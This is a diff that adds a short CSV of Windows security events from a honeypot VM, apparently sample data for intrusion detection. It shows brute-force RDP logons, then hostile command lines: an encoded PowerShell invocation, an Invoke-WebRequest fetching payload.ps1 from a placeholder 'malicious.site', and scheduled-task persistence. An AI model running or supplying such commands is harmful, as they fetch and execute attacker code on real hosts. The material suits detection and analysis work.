@@ -1,0 +1,10 @@
+Timestamp,EventID,EventType,Username,SourceIP,LogonType,ProcessName,CommandLine,Status,Host
+2025-06-11 00:13:41,4625,FailedLogon,administrator,45.83.193.21,10,,,Failure,HONEYPOT-VM
+2025-06-11 01:44:37,4625,FailedLogon,administrator,62.210.125.88,10,,,Failure,HONEYPOT-VM
+2025-06-11 02:15:54,4624,SuccessfulLogon,administrator,185.225.73.44,10,,,Success,HONEYPOT-VM
+2025-06-11 02:16:28,4688,ProcessCreate,administrator,185.225.73.44,,powershell.exe,powershell -nop -enc SQBFAFgA,Malicious,HONEYPOT-VM
+2025-06-11 02:16:55,4672,PrivilegeEscalation,administrator,185.225.73.44,,,Admin privileges assigned,Critical,HONEYPOT-VM
+2025-06-12 02:11:05,4625,FailedLogon,administrator,45.83.193.21,10,,,Failure,HONEYPOT-VM
+2025-06-12 02:11:36,4624,SuccessfulLogon,administrator,185.220.101.1,10,,,Success,HONEYPOT-VM
+2025-06-12 02:12:11,4688,ProcessCreate,administrator,185.220.101.1,,powershell.exe,Invoke-WebRequest http://malicious.site/payload.ps1,Malicious,HONEYPOT-VM
+2025-06-12 04:03:21,4688,ProcessCreate,administrator,185.220.101.1,,schtasks.exe,schtasks /create /sc minute,Persistence,HONEYPOT-VM
